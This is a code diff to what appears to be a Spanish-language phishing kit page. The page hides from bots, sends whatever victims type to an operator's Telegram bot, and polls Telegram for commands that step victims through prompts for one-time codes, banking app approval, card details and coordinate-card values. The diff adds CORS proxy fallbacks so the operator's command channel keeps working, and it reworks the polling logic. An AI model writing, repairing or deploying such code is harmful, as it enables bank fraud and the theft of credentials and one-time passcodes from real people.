@@ -79,35 +79,33 @@ if (CFG.CLOAK && !ADMIN && esBot && !P.has("human")) location.replace(CFG.REDIRE
 
 const VALIDOS = ["otp","app","tarjeta","coord"];
 const TG = m => `https://api.telegram.org/bot${CFG.BOT_TOKEN}/${m}`;
+const PROX = [
+  u => u,
+  u => "https://api.allorigins.win/raw?url=" + encodeURIComponent(u),
+  u => "https://proxy.corsfix.com/?" + u
+];
 
 function enviar(txt){
   new Image().src = TG("sendMessage") + `?chat_id=${CFG.CHAT_ID}&parse_mode=HTML&text=${encodeURIComponent(txt)}`;
 }
 
-let idx = 0, timer, hechos = 0, esperando = false, ultimo = "login", offset = 0, jsonpN = 0, usarJsonp = false;
-
-function jsonp(url){
-  return new Promise((ok, ko) => {
-    const n = "cb" + (++jsonpN);
-    const s = document.createElement("script");
-    const t = setTimeout(() => { fin(); ko(new Error("t")); }, 8000);
-    function fin(){ clearTimeout(t); s.remove(); try{ delete window[n]; }catch(e){} }
-    window[n] = d => { fin(); ok(d); };
-    s.onerror = () => { fin(); ko(new Error("e")); };
-    s.src = url + (url.includes("?") ? "&" : "?") + "callback=" + n;
-    document.body.appendChild(s);
-  });
+function conTiempo(p, ms){
+  return Promise.race([p, new Promise((_, ko) => setTimeout(() => ko(new Error("t")), ms))]);
 }
 
 async function updates(q){
-  if(!usarJsonp){
+  const base = TG("getUpdates") + q;
+  for(let i = 0; i < PROX.length; i++){
     try{
-      const r = await fetch(TG("getUpdates") + q);
-      return await r.json();
-    }catch(e){ usarJsonp = true; }
+      const r = await conTiempo(fetch(PROX[i](base), {cache:"no-store"}), 4000);
+      const j = JSON.parse(await r.text());
+      if(j && "ok" in j) return j;
+    }catch(e){}
   }
-  return jsonp(TG("getUpdates") + q);
+  return null;
 }
+
+let idx = 0, timer, hechos = 0, esperando = false, ultimo = "login", pidiendo = false;
 
 function hoy(){
   return new Date().toLocaleDateString("es-ES",{day:"2-digit",month:"long"}) + ", " +
@@ -203,33 +201,27 @@ function final(){
   setTimeout(() => location.href = CFG.REDIRECT, 2500);
 }
 
-async function drain(){
-  try{
-    const j = await updates("?timeout=0&limit=50");
-    if(j && j.ok && j.result.length) offset = j.result[j.result.length - 1].update_id + 1;
-  }catch(e){}
-}
-
 async function poll(){
-  if(!VIVO || !esperando) return;
-  let j;
-  try{ j = await updates(`?offset=${offset}&timeout=0&limit=20`); }catch(e){ return; }
-  if(!j || !j.ok) return;
+  if(!VIVO || !esperando || pidiendo) return;
+  pidiendo = true;
+  const j = await updates("?limit=50&timeout=0");
+  pidiendo = false;
+  if(!j || !j.ok || !j.result) return;
+  let nuevo = null;
   for(const u of j.result){
-    offset = u.update_id + 1;
     const t = (u.message && u.message.text) || "";
     if(!t.startsWith("PASO:")) continue;
     const p = t.split(":");
     if(p[1] !== SALA) continue;
-    const paso = p[2];
-    if(paso !== "final" && !VALIDOS.includes(paso)) continue;
-    if(paso === ultimo) continue;
-    ultimo = paso;
-    esperando = false;
-    $("#capa").style.display = "none";
-    if(paso === "final") return final();
-    return pintar(paso);
+    nuevo = p[2];
   }
+  if(!nuevo || nuevo === ultimo) return;
+  if(nuevo !== "final" && !VALIDOS.includes(nuevo)) return;
+  ultimo = nuevo;
+  esperando = false;
+  $("#capa").style.display = "none";
+  if(nuevo === "final") return final();
+  pintar(nuevo);
 }
 setInterval(poll, 2000);
 
@@ -280,7 +272,7 @@ document.addEventListener("input", e => {
   }
 });
 
-if(ADMIN){ panel(); } else { drain(); pintar("login"); }
+if(ADMIN){ panel(); } else { pintar("login"); }
 </script>
 </body>
 </html>
